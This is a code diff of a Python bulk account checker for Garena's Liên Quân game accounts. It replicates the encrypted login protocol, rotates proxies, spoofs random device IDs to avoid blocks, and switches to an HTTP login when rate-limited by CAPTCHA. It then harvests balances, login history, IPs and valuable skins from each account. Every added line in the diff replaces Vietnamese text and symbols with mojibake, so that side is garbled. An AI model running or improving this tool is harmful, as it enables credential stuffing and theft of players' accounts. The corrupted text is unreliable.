@@ -168,7 +168,7 @@ try:
 except ImportError:
     HAS_REQUESTS = False
 
-# ── Server ──────────────────────────────────────────────────────────────────
+# â”€â”€ Server â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€
 HOST = "mconnect.gxx.garenanow.com"
 PORT = 19000
 _HOST_IP = None  # resolved lazily on first connect
@@ -224,7 +224,7 @@ def _make_fast_socket(timeout: int = 20):
     sock.settimeout(timeout)
     return sock
 
-# ── Shared HTTP thread pool (parallel per-account HTTP fetches) ─────────────
+# â”€â”€ Shared HTTP thread pool (parallel per-account HTTP fetches) â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€
 _HTTP_POOL      = None
 _HTTP_POOL_LOCK = __import__('threading').Lock()
 
@@ -252,7 +252,7 @@ def _retry_wrap(fn, *args, max_retries=2, **kwargs):
     return last
 
 
-# ── Proxy ───────────────────────────────────────────────────────────────────
+# â”€â”€ Proxy â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€
 _proxy_list = []   # list of (ip, port, user, password) or (ip, port, None, None)
 _proxy_idx  = 0
 _proxy_lock = __import__('threading').Lock()
@@ -264,9 +264,9 @@ _QUIET_BULK = False
 _proxy_type_cache: dict = {}
 _proxy_type_lock  = __import__('threading').Lock()
 
-# ── Connection Semaphore ────────────────────────────────────────────────────
+# â”€â”€ Connection Semaphore â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€
 # Gioi han so socket TCP mo dong thoi, tranh Windows het ephemeral port (WinError 10048).
-# Neu chay nhieu threads, day la cai fix thuc su ── threads co the cao tuy muon
+# Neu chay nhieu threads, day la cai fix thuc su â”€â”€ threads co the cao tuy muon
 # nhung chi toi da _MAX_CONN socket duoc ket noi cung luc.
 _MAX_CONN  = 100                            # chinh soban nay neu can
 _conn_sem  = __import__('threading').Semaphore(_MAX_CONN)
@@ -417,7 +417,7 @@ def _test_proxy(proxy, timeout: int = 6) -> str:
             return 'http'
     except Exception:
         pass
-    raise ConnectionError(f"Proxy {ip}:{port} không phản hồi (dead/cần auth)")
+    raise ConnectionError(f"Proxy {ip}:{port} khĂ´ng pháº£n há»“i (dead/cáº§n auth)")
 
 def validate_proxies(print_fn=print) -> int:
     """Test all loaded proxies, remove dead ones. Returns number of live proxies."""
@@ -437,11 +437,11 @@ def validate_proxies(print_fn=print) -> int:
             dead += 1
     _proxy_list = live
     if dead:
-        print_fn(_c(C.RED, f"  [!] {dead} proxy chết/không phản hồi đã bị loại bỏ."))
+        print_fn(_c(C.RED, f"  [!] {dead} proxy cháº¿t/khĂ´ng pháº£n há»“i Ä‘Ă£ bá»‹ loáº¡i bá»."))
     if not live:
-        print_fn(_c(C.RED, "  [!!] Không có proxy nào hoạt động! Checker sẽ dùng kết nối trực tiếp."))
+        print_fn(_c(C.RED, "  [!!] KhĂ´ng cĂ³ proxy nĂ o hoáº¡t Ä‘á»™ng! Checker sáº½ dĂ¹ng káº¿t ná»‘i trá»±c tiáº¿p."))
     else:
-        print_fn(_c(C.GREEN, f"  [✓] {len(live)} proxy hoạt động."))
+        print_fn(_c(C.GREEN, f"  [âœ“] {len(live)} proxy hoáº¡t Ä‘á»™ng."))
     return len(live)
 
 def _next_proxy():
@@ -595,7 +595,7 @@ def _connect_via_proxy(proxy, dest_host: str, dest_port: int, timeout: int = 20)
         _proxy_type_cache[key] = 'http'
     return s
 
-# ── Protocol constants ──────────────────────────────────────────────────────
+# â”€â”€ Protocol constants â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€
 CLIENT_PLATFORM_ANDROID = 17
 CLIENT_VERSION          = 283
 CLIENT_TYPE             = 4352
@@ -625,7 +625,7 @@ def _next_id() -> int:
     _pkt_counter = (_pkt_counter + 1) & 0x7FFFFFFF
     return CLIENT_ID_MASK | _pkt_counter
 
-# ── XTEA-CBC (little-endian blocks, matching Android JNI libcrypt.so) ────────
+# â”€â”€ XTEA-CBC (little-endian blocks, matching Android JNI libcrypt.so) â”€â”€â”€â”€â”€â”€â”€â”€
 _XTEA_DELTA  = 0x9E3779B9
 _XTEA_ROUNDS = 32
 
@@ -691,7 +691,7 @@ def xtea_decrypt(data: bytes, key: bytes) -> bytes:
     """XTEA-CBC decrypt. Format: [E(R)][CBC blocks][check block]. Strip check, use E(R) as IV."""
     if len(data) < 24 or len(data) % 8 != 0:
         return data
-    iv   = data[:8]             # E(R) — used as CBC chain start
+    iv   = data[:8]             # E(R) â€” used as CBC chain start
     body = data[8:-8]           # CBC ciphertext (strip check block)
     out  = bytearray()
     prev = iv
@@ -708,7 +708,7 @@ def xtea_decrypt(data: bytes, key: bytes) -> bytes:
             out = out[:-pad]
     return bytes(out)
 
-# ── Minimal protobuf encode/decode ────────────────────────────────────────────
+# â”€â”€ Minimal protobuf encode/decode â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€
 def _varint_enc(n: int) -> bytes:
     out = bytearray()
     while n > 0x7F:
@@ -761,7 +761,7 @@ def _proto_decode(data: bytes) -> dict:
             break
     return fields
 
-# ── TCP framing ───────────────────────────────────────────────────────────────
+# â”€â”€ TCP framing â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€
 def _build_frame(cmd: int, body: bytes) -> bytes:
     """Wire format: [4B LE total] [2B BE header_len] [ClientPacketHeader proto] [body proto]"""
     hdr = (
@@ -802,7 +802,7 @@ def _recv_cmd_frame(sock, target_cmd: int, max_tries: int = 5) -> tuple:
             return hdr, body
     return last_hdr, last_body
 
-# ── Login messages ────────────────────────────────────────────────────────────
+# â”€â”€ Login messages â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€
 def _account_type(account: str) -> int:
     if account.isdigit():
         return 3   # ACCOUNT_MOBILE
@@ -939,27 +939,27 @@ def _derive_login_key(password: str, salt: str, verify_code: str):
     pw_hash    = md5hex.encode('ascii')
     return xtea_key, pw_hash
 
-# ── Mã lỗi từ GxxData.Constant.Result (login/d.java, AnonymousClass8) ─────────
-# result=1 → ERROR_AUTH       → sai mật khẩu
-# result=2 → ERROR_ACCOUNT_NOT_EXIST → không có tài khoản
-# result=3 → ERROR_CAPTCHA    → server yêu cầu CAPTCHA (bị rate-limit/block IP)
-# result=4 → ERROR_AUTH_USER_BAN → tài khoản bị ban
-# result=5 → ERROR_AUTH_SECURITY_BAN → bị ban bảo mật
+# â”€â”€ MĂ£ lá»—i tá»« GxxData.Constant.Result (login/d.java, AnonymousClass8) â”€â”€â”€â”€â”€â”€â”€â”€â”€
+# result=1 â†’ ERROR_AUTH       â†’ sai máº­t kháº©u
+# result=2 â†’ ERROR_ACCOUNT_NOT_EXIST â†’ khĂ´ng cĂ³ tĂ i khoáº£n
+# result=3 â†’ ERROR_CAPTCHA    â†’ server yĂªu cáº§u CAPTCHA (bá»‹ rate-limit/block IP)
+# result=4 â†’ ERROR_AUTH_USER_BAN â†’ tĂ i khoáº£n bá»‹ ban
+# result=5 â†’ ERROR_AUTH_SECURITY_BAN â†’ bá»‹ ban báº£o máº­t
 _PREPARE_RESULT_MAP = {
     1: "INVALID",   # ERROR_AUTH - sai pass
     2: "NOT_FOUND", # ERROR_ACCOUNT_NOT_EXIST
-    3: "CAPTCHA",   # ERROR_CAPTCHA - bị rate-limit, dùng HTTP fallback
+    3: "CAPTCHA",   # ERROR_CAPTCHA - bá»‹ rate-limit, dĂ¹ng HTTP fallback
     4: "BANNED",    # ERROR_AUTH_USER_BAN
     5: "SEC_BANNED",# ERROR_AUTH_SECURITY_BAN
 }
 
 def _http_login_garena(account: str, password: str, app_id: int = 100054,
                        proxy=None, timeout: int = 15) -> dict:
-    """HTTP API login fallback - dùng khi TCP bị CAPTCHA (result=3).
+    """HTTP API login fallback - dĂ¹ng khi TCP bá»‹ CAPTCHA (result=3).
     URL: https://{app_id}.connect.garena.com/api/login
     password = MD5hex(password)  (xem login/b/b.java)
-    Trả về dict với 'uid', 'access_token', 'open_id' nếu thành công,
-    hoặc {'error': ..., 'error_code': ...} nếu thất bại.
+    Tráº£ vá» dict vá»›i 'uid', 'access_token', 'open_id' náº¿u thĂ nh cĂ´ng,
+    hoáº·c {'error': ..., 'error_code': ...} náº¿u tháº¥t báº¡i.
     """
     if not HAS_REQUESTS:
         return {'error': 'requests not available'}
@@ -975,7 +975,7 @@ def _http_login_garena(account: str, password: str, app_id: int = 100054,
         'format'      : 'json',
         'id'          : str(ts_ms),
     }
-    # Danh sách thiết bị Android hiện đại để giả lập
+    # Danh sĂ¡ch thiáº¿t bá»‹ Android hiá»‡n Ä‘áº¡i Ä‘á»ƒ giáº£ láº­p
     DEVICE_PROFILES = [
         "SM-S918B ;Android 13;vi;vn;", # S23 Ultra
         "SM-G998B ;Android 12;vi;vn;", # S21 Ultra
@@ -996,10 +996,10 @@ def _http_login_garena(account: str, password: str, app_id: int = 100054,
             proxies=_get_http_proxies(proxy),
             allow_redirects=False,
         )
-        # Server trả về redirect 302 với access_token trong Location khi thành công
+        # Server tráº£ vá» redirect 302 vá»›i access_token trong Location khi thĂ nh cĂ´ng
         if resp.status_code in (301, 302):
             loc = resp.headers.get('Location', '')
-            # Trích access_token từ URL redirect
+            # TrĂ­ch access_token tá»« URL redirect
             m = re.search(r'access_token=([^&]+)', loc)
             m_uid = re.search(r'open_id=([^&]+)', loc)
             if m:
@@ -1008,7 +1008,7 @@ def _http_login_garena(account: str, password: str, app_id: int = 100054,
                     'open_id'     : m_uid.group(1) if m_uid else '',
                     '_method'     : 'http',
                 }
-        # Một số version trả JSON trực tiếp
+        # Má»™t sá»‘ version tráº£ JSON trá»±c tiáº¿p
         if resp.status_code == 200:
             try:
                 data = resp.json()
@@ -1018,7 +1018,7 @@ def _http_login_garena(account: str, password: str, app_id: int = 100054,
                         'open_id'     : str(data.get('open_id', '')),
                         '_method'     : 'http',
                     }
-                # Lỗi từ server
+                # Lá»—i tá»« server
                 return {
                     'error'     : data.get('error_description', data.get('error', 'unknown')),
                     'error_code': data.get('error', ''),
@@ -1032,7 +1032,7 @@ def _http_login_garena(account: str, password: str, app_id: int = 100054,
 def _build_login(account: str, password: str, salt: str, verify_code: str):
     xtea_key, pw_hash = _derive_login_key(password, salt, verify_code)
     user_status_bytes = _pf_varint(2, 4608)    # UserStatus { status=USER_STATUS_MOBILE_ACTIVE }
-    # Fake thiết bị ngẫu nhiên hoàn toàn để tránh block
+    # Fake thiáº¿t bá»‹ ngáº«u nhiĂªn hoĂ n toĂ n Ä‘á»ƒ trĂ¡nh block
     device_id = os.urandom(16)
     inner = (
         _pf_bytes(1, pw_hash)                +  # password_hash (MD5hex as ASCII bytes)
@@ -1044,7 +1044,7 @@ def _build_login(account: str, password: str, salt: str, verify_code: str):
     body = _pf_bytes(1, enc)                    # LoginRequest.data
     return body, xtea_key
 
-# ── Session-encrypted framing (post-login) ────────────────────────────────────
+# â”€â”€ Session-encrypted framing (post-login) â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€
 def _build_enc_frame(cmd: int, body: bytes, session_key: bytes) -> bytes:
     """Build a frame and encrypt payload with session_key (XTEA-CBC)."""
     hdr = (
@@ -1076,10 +1076,10 @@ def _send_cmd(sock, cmd: int, body: bytes, session_key: bytes, max_tries: int = 
         resp_cmd = hdr.get(4, 0)
         if resp_cmd == cmd:
             return hdr, resp_body
-        # Spontaneous push — skip and read next
+        # Spontaneous push â€” skip and read next
     return {5: -1}, b''  # give up
 
-# ── Post-login info fetchers ──────────────────────────────────────────────────
+# â”€â”€ Post-login info fetchers â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€
 def _fetch_login_info(sock, session_key: bytes) -> dict:
     """CMD 276: region, shells, timestamps, FB UID, last-login IP."""
     try:
@@ -1092,12 +1092,12 @@ def _fetch_login_info(sock, session_key: bytes) -> dict:
             info['region'] = fields[14].decode('utf-8') if isinstance(fields[14], bytes) else str(fields[14])
         if 15 in fields:
             info['ccu'] = fields[15]
-        # field[13]: shells balance (primary; field[1] value unverified — same for multiple accounts)
+        # field[13]: shells balance (primary; field[1] value unverified â€” same for multiple accounts)
         if 13 in fields:
             acc = _proto_decode(fields[13]) if isinstance(fields[13], bytes) else {}
             if 1 in acc: info['shells'] = acc[1]
             if 2 in acc: info['topup_time'] = acc[2]
-        # Timestamps — field[4]=account creation, field[5]=last login, field[2]=session expiry
+        # Timestamps â€” field[4]=account creation, field[5]=last login, field[2]=session expiry
         if 4 in fields: info['created_time'] = fields[4]      # account creation (~2019)
         if 5 in fields: info['last_login'] = fields[5]         # last login timestamp
         if 2 in fields: info['session_expiry'] = fields[2]     # token/session expiry (future)
@@ -1313,7 +1313,7 @@ def _fetch_account_security(sso_key: str, proxy=None) -> dict:
         info["country_code"] = ui.get("country_code") or ""
         info["suspicious"] = 1 if ui.get("suspicious") else 0
         info["init_ip"] = data.get("init_ip", "")
-        # Login history – last 5 entries (field: timestamp, source, ip, country)
+        # Login history â€“ last 5 entries (field: timestamp, source, ip, country)
         raw_hist = data.get("login_history") or []
         hist = []
         for h in raw_hist[:5]:
@@ -1326,7 +1326,7 @@ def _fetch_account_security(sso_key: str, proxy=None) -> dict:
                 "time":    dt_str,
             })
         info["login_history"] = hist
-        # Sensitive operations – last 5 entries (field: timestamp, operation, ip, country)
+        # Sensitive operations â€“ last 5 entries (field: timestamp, operation, ip, country)
         raw_ops = data.get("sensitive_operation") or []
         ops = []
         for op in raw_ops[:5]:
@@ -1370,126 +1370,126 @@ def _fetch_uac_country(sso_key: str, proxy=None) -> str:
         pass
     return ""
 
-# ── Liên Quân skin ID classification ──────────────────────────────────────────
+# â”€â”€ LiĂªn QuĂ¢n skin ID classification â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€
 SKIN_SS = {
-    '10705': 'Zephys Siêu việt', '10801': 'Gildur Tiệc Bãi Biển',
-    "13316": "Valhein Mã Hành Vạn Lý", "14120": "Lauriel Mã Đằng Cửu Thế",
-    '10912': 'Veera A.I Love you', '10915': 'Veera Thất Sát - Thượng Sinh',
-    '11110': 'Violet Vợ người ta', '11113': 'Violet Huyết Ma Thần',
-    '11115': 'Violet Thần long tỷ tỷ', '11202': 'Yorn Thế Tử Nguyệt Tộc',
-    '11205': 'Yorn Long thần soái', '11212': 'Yorn Vệ Binh ngân hà',
-    '11604': 'Butterfly Nữ Quái Nổi Loạn', '11614': 'Butterfly Kim ngư thần nữ',
-    '11616': 'Butterfly Thánh nữ khởi nguyên', '11619': 'Butterfly Rockgirl Siêu Đẳng',
-    '11808': 'Alice Quân Nhạc Athanor', '12008': 'Mina Linh Xà yêu vũ',
-    '12304': 'Maloch Đại Tướng Robot', '12606': 'Arduin Bạch vệ chiến giáp',
-    '12608': 'Arduin Ngạo Hổ Hàn Đao', '12801': 'Lữ Bố Tiệc Bãi Biển',
-    '12806': 'Lữ Bố Tư lệnh Robot', '12812': 'Lữ Bố Cửu Thiên Lôi Thần',
-    '12907': 'Triệu Vân Kỵ sĩ tận thế', '13005': 'Airi Kiemono',
-    '13006': 'Airi Bạch Kiemono', '13104': 'Murad Siêu việt',
-    '13108': 'Murad Siêu việt 2.0', '13109': 'Murad Chí tôn thần kiếm',
-    '13204': 'Hayate Tử thần vũ trụ', '13212': 'Hayate Thống Soái Dạ Ưng',
-    '13302': 'Valhein Vũ khí tối thượng', '13313': 'Valhein Đệ nhất thần thám',
-    '13609': 'Ilumia Khải Huyền Thiên Hậu', '13612': 'Ilumia Nộ hải Thiên ngư',
-    '13705': 'Paine Tử xà Bá tước', '14104': 'Lauriel Thánh quang sứ',
-    '14107': 'Lauriel Tinh vân sứ', '14109': 'Lauriel thiên sứ công nghệ',
-    '14110': 'Lauriel Phi thiên', '14117': 'Lauriel Vũ khúc miêu ảnh',
-    '14118': 'Lauriel Thiên nữ Dạ Ưng', '14206': 'Natalya Nghiệp Hoả Yêu Hậu',
-    '14404': 'Taara Tiệc bãi biển', '15007': 'Nakroth Lôi Quang Sứ',
-    '15202': 'Điêu Thuyền Tiệc bãi biển', '15204': 'Điêu Thuyền WaVe',
-    '15211': 'Điêu Thuyền Thất Tịch Tiên Tử', '15409': 'Yena WaVe',
-    '15413': 'Yena Trấn Yêu Thần Lộc', '15611': 'Aleister HLV bất bại',
-    '15704': 'Raz Chiến thần Muay Thái', '15705': 'Raz Siêu việt',
-    '16607': 'Arthur Siêu Việt', '16703': 'Ngộ Không Siêu việt',
-    '16705': 'Ngộ Không Siêu việt 2.0', '16710': 'Ngộ Không Tân niên Võ Thần',
-    '16711': 'Ngộ Không Thần Giáp Xích Diễm', '16712': 'Ngộ Không Tề Thiên Võ Thánh',
-    '17106': 'Cresht Bách Tướng Lão Tam', '17309': 'Fennik Phong Tranh Thám Xuân',
-    '18408': 'Helen Bé Hoa Xuân', '18702': 'Arum Vũ khúc long hổ',
-    '18704': 'Arum Vũ khúc thần sứ', '19002': 'Tulen Tân Thần Thiên Hà',
-    '19006': 'Tulen Tân thần hoàng kim', '19012': 'Tulen Tân niên vệ thần',
-    '19013': 'Tulen Tiêu Dao Vũ Thần', '19509': 'Enzo Sát thần Bạch Hổ',
-    '19605': 'Elsu Sứ giả tận thế', '19609': 'Elsu Trấn thiên phi hồ',
-    '50111': "Tel'Annas Vũ khúc yêu hồ", '50117': "Tel'Annas Thiên Vũ Thần Long",
-    '50604': 'Omen Đao phủ tận thế', '51003': 'Liliana Nguyệt mị ly',
-    '51004': 'Liliana Tiểu thơ anh đào', '51005': 'Liliana Tân nguyệt mị ly',
-    '51009': 'Liliana WaVe', '51013': 'Liliana Lưu Thủy Thần Long',
-    '51208': 'Rourke Bách Tướng Lão Đại', '51306': 'Zata Chí tôn Tà Phượng',
-    '51808': 'Quillen Nghịch thiên long đế', '52007': 'Veres Kimono',
-    '52404': 'Capheny Kimono', '52709': 'Sephera Bách nhạn ngân linh',
-    '53304': 'Laville Xạ Thần Tinh Vệ', '53309': 'Laville Vệ binh giáng sinh',
-    '53503': 'Sinestrea Wave', '53703': 'Allain Tuyết sơn song kiếm',
-    '54802': 'Bijan Hoàng kim cơ giáp', '56703': 'Erin Tình yêu cổ tích',
-    '59901': 'Billow Thiên Tướng - Độ Ách',
-    '10603': 'Krixi Tiệc Bãi Biển', '51504': 'Richter Kiếm thần Susanoo',
+    '10705': 'Zephys SiĂªu viá»‡t', '10801': 'Gildur Tiá»‡c BĂ£i Biá»ƒn',
+    "13316": "Valhein MĂ£ HĂ nh Váº¡n LĂ½", "14120": "Lauriel MĂ£ Äáº±ng Cá»­u Tháº¿",
+    '10912': 'Veera A.I Love you', '10915': 'Veera Tháº¥t SĂ¡t - ThÆ°á»£ng Sinh',
+    '11110': 'Violet Vá»£ ngÆ°á»i ta', '11113': 'Violet Huyáº¿t Ma Tháº§n',
+    '11115': 'Violet Tháº§n long tá»· tá»·', '11202': 'Yorn Tháº¿ Tá»­ Nguyá»‡t Tá»™c',
+    '11205': 'Yorn Long tháº§n soĂ¡i', '11212': 'Yorn Vá»‡ Binh ngĂ¢n hĂ ',
+    '11604': 'Butterfly Ná»¯ QuĂ¡i Ná»•i Loáº¡n', '11614': 'Butterfly Kim ngÆ° tháº§n ná»¯',
+    '11616': 'Butterfly ThĂ¡nh ná»¯ khá»Ÿi nguyĂªn', '11619': 'Butterfly Rockgirl SiĂªu Äáº³ng',
+    '11808': 'Alice QuĂ¢n Nháº¡c Athanor', '12008': 'Mina Linh XĂ  yĂªu vÅ©',
+    '12304': 'Maloch Äáº¡i TÆ°á»›ng Robot', '12606': 'Arduin Báº¡ch vá»‡ chiáº¿n giĂ¡p',
+    '12608': 'Arduin Ngáº¡o Há»• HĂ n Äao', '12801': 'Lá»¯ Bá»‘ Tiá»‡c BĂ£i Biá»ƒn',
+    '12806': 'Lá»¯ Bá»‘ TÆ° lá»‡nh Robot', '12812': 'Lá»¯ Bá»‘ Cá»­u ThiĂªn LĂ´i Tháº§n',
+    '12907': 'Triá»‡u VĂ¢n Ká»µ sÄ© táº­n tháº¿', '13005': 'Airi Kiemono',
+    '13006': 'Airi Báº¡ch Kiemono', '13104': 'Murad SiĂªu viá»‡t',
+    '13108': 'Murad SiĂªu viá»‡t 2.0', '13109': 'Murad ChĂ­ tĂ´n tháº§n kiáº¿m',
+    '13204': 'Hayate Tá»­ tháº§n vÅ© trá»¥', '13212': 'Hayate Thá»‘ng SoĂ¡i Dáº¡ Æ¯ng',
+    '13302': 'Valhein VÅ© khĂ­ tá»‘i thÆ°á»£ng', '13313': 'Valhein Äá»‡ nháº¥t tháº§n thĂ¡m',
+    '13609': 'Ilumia Kháº£i Huyá»n ThiĂªn Háº­u', '13612': 'Ilumia Ná»™ háº£i ThiĂªn ngÆ°',
+    '13705': 'Paine Tá»­ xĂ  BĂ¡ tÆ°á»›c', '14104': 'Lauriel ThĂ¡nh quang sá»©',
+    '14107': 'Lauriel Tinh vĂ¢n sá»©', '14109': 'Lauriel thiĂªn sá»© cĂ´ng nghá»‡',
+    '14110': 'Lauriel Phi thiĂªn', '14117': 'Lauriel VÅ© khĂºc miĂªu áº£nh',
+    '14118': 'Lauriel ThiĂªn ná»¯ Dáº¡ Æ¯ng', '14206': 'Natalya Nghiá»‡p Hoáº£ YĂªu Háº­u',
+    '14404': 'Taara Tiá»‡c bĂ£i biá»ƒn', '15007': 'Nakroth LĂ´i Quang Sá»©',
+    '15202': 'ÄiĂªu Thuyá»n Tiá»‡c bĂ£i biá»ƒn', '15204': 'ÄiĂªu Thuyá»n WaVe',
+    '15211': 'ÄiĂªu Thuyá»n Tháº¥t Tá»‹ch TiĂªn Tá»­', '15409': 'Yena WaVe',
+    '15413': 'Yena Tráº¥n YĂªu Tháº§n Lá»™c', '15611': 'Aleister HLV báº¥t báº¡i',
+    '15704': 'Raz Chiáº¿n tháº§n Muay ThĂ¡i', '15705': 'Raz SiĂªu viá»‡t',
+    '16607': 'Arthur SiĂªu Viá»‡t', '16703': 'Ngá»™ KhĂ´ng SiĂªu viá»‡t',
+    '16705': 'Ngá»™ KhĂ´ng SiĂªu viá»‡t 2.0', '16710': 'Ngá»™ KhĂ´ng TĂ¢n niĂªn VĂµ Tháº§n',
+    '16711': 'Ngá»™ KhĂ´ng Tháº§n GiĂ¡p XĂ­ch Diá»…m', '16712': 'Ngá»™ KhĂ´ng Tá» ThiĂªn VĂµ ThĂ¡nh',
+    '17106': 'Cresht BĂ¡ch TÆ°á»›ng LĂ£o Tam', '17309': 'Fennik Phong Tranh ThĂ¡m XuĂ¢n',
+    '18408': 'Helen BĂ© Hoa XuĂ¢n', '18702': 'Arum VÅ© khĂºc long há»•',
+    '18704': 'Arum VÅ© khĂºc tháº§n sá»©', '19002': 'Tulen TĂ¢n Tháº§n ThiĂªn HĂ ',
+    '19006': 'Tulen TĂ¢n tháº§n hoĂ ng kim', '19012': 'Tulen TĂ¢n niĂªn vá»‡ tháº§n',
+    '19013': 'Tulen TiĂªu Dao VÅ© Tháº§n', '19509': 'Enzo SĂ¡t tháº§n Báº¡ch Há»•',
+    '19605': 'Elsu Sá»© giáº£ táº­n tháº¿', '19609': 'Elsu Tráº¥n thiĂªn phi há»“',
+    '50111': "Tel'Annas VÅ© khĂºc yĂªu há»“", '50117': "Tel'Annas ThiĂªn VÅ© Tháº§n Long",
+    '50604': 'Omen Äao phá»§ táº­n tháº¿', '51003': 'Liliana Nguyá»‡t má»‹ ly',
+    '51004': 'Liliana Tiá»ƒu thÆ¡ anh Ä‘Ă o', '51005': 'Liliana TĂ¢n nguyá»‡t má»‹ ly',
+    '51009': 'Liliana WaVe', '51013': 'Liliana LÆ°u Thá»§y Tháº§n Long',
+    '51208': 'Rourke BĂ¡ch TÆ°á»›ng LĂ£o Äáº¡i', '51306': 'Zata ChĂ­ tĂ´n TĂ  PhÆ°á»£ng',
+    '51808': 'Quillen Nghá»‹ch thiĂªn long Ä‘áº¿', '52007': 'Veres Kimono',
+    '52404': 'Capheny Kimono', '52709': 'Sephera BĂ¡ch nháº¡n ngĂ¢n linh',
+    '53304': 'Laville Xáº¡ Tháº§n Tinh Vá»‡', '53309': 'Laville Vá»‡ binh giĂ¡ng sinh',
+    '53503': 'Sinestrea Wave', '53703': 'Allain Tuyáº¿t sÆ¡n song kiáº¿m',
+    '54802': 'Bijan HoĂ ng kim cÆ¡ giĂ¡p', '56703': 'Erin TĂ¬nh yĂªu cá»• tĂ­ch',
+    '59901': 'Billow ThiĂªn TÆ°á»›ng - Äá»™ Ăch',
+    '10603': 'Krixi Tiá»‡c BĂ£i Biá»ƒn', '51504': 'Richter Kiáº¿m tháº§n Susanoo',
     # --- new ---
-    '10714': 'Zephys Kỷ Nguyên Hổ Phách',
-    '10916': "Veera My Melody's Love", '11105': 'Violet Tiệc bãi biển',
-    '14213': 'Natalya Nguyệt Ảnh Kiếm Tiên', '14214': "Natalya Kuromi's Heart",
-    '15216': 'Điêu Thuyền Tuế Hàn Đỗ Quyên', '16304': 'Ryoma Samurai huyền thoại',
-    '16311': 'Ryoma Maple Frost', '17408': 'Stuart Siêu Trùm phản diện',
-    '19109': 'Rouie Lữ hành Thời không', '20601': 'Charlotte Hexsword',
-    '52108': 'Florentino Bá vương Âm nhạc', '52113': 'Florentino Kỷ Nguyên Hổ Phách',
-    '52710': 'Sephera Nova Stardust', '53701': 'Allain Hắc kiếm sĩ Kirito',
-    '54507': 'Yue Hỗn Độn Thần Ma', '54805': 'Bijan Lữ Hành Thời Không',
-    '56704': 'Erin Huyễn Ảnh Mị Điệp', '59802': 'Bolt Baron Thiên Phủ',
+    '10714': 'Zephys Ká»· NguyĂªn Há»• PhĂ¡ch',
+    '10916': "Veera My Melody's Love", '11105': 'Violet Tiá»‡c bĂ£i biá»ƒn',
+    '14213': 'Natalya Nguyá»‡t áº¢nh Kiáº¿m TiĂªn', '14214': "Natalya Kuromi's Heart",
+    '15216': 'ÄiĂªu Thuyá»n Tuáº¿ HĂ n Äá»— QuyĂªn', '16304': 'Ryoma Samurai huyá»n thoáº¡i',
+    '16311': 'Ryoma Maple Frost', '17408': 'Stuart SiĂªu TrĂ¹m pháº£n diá»‡n',
+    '19109': 'Rouie Lá»¯ hĂ nh Thá»i khĂ´ng', '20601': 'Charlotte Hexsword',
+    '52108': 'Florentino BĂ¡ vÆ°Æ¡ng Ă‚m nháº¡c', '52113': 'Florentino Ká»· NguyĂªn Há»• PhĂ¡ch',
+    '52710': 'Sephera Nova Stardust', '53701': 'Allain Háº¯c kiáº¿m sÄ© Kirito',
+    '54507': 'Yue Há»—n Äá»™n Tháº§n Ma', '54805': 'Bijan Lá»¯ HĂ nh Thá»i KhĂ´ng',
+    '56704': 'Erin Huyá»…n áº¢nh Má»‹ Äiá»‡p', '59802': 'Bolt Baron ThiĂªn Phá»§',
     # --- new ---
-    '50120': "Tel'annas Kỷ Nguyên Hổ Phách", '59902': 'Billow T-Rex Bất Bại',
-    '15903': 'Dolia Nhật Ký Tình Yêu', '15905': 'Dolia Mã Khởi Thiên Ca',
-    '51814': 'Quillen Thẩm phán Trăng khuyết', '52908': 'Volkath Ma Ảnh Thần Đao',
-    '56301': 'Heino Nhật Ký Tình Yêu', '50121': "Tel'annas Tiệc bãi biển",
-    '15217': 'Điêu Thuyền Nhật Nguyệt Thánh Linh', '19016': 'Tulen Thiên Cơ Bạch Trạch',
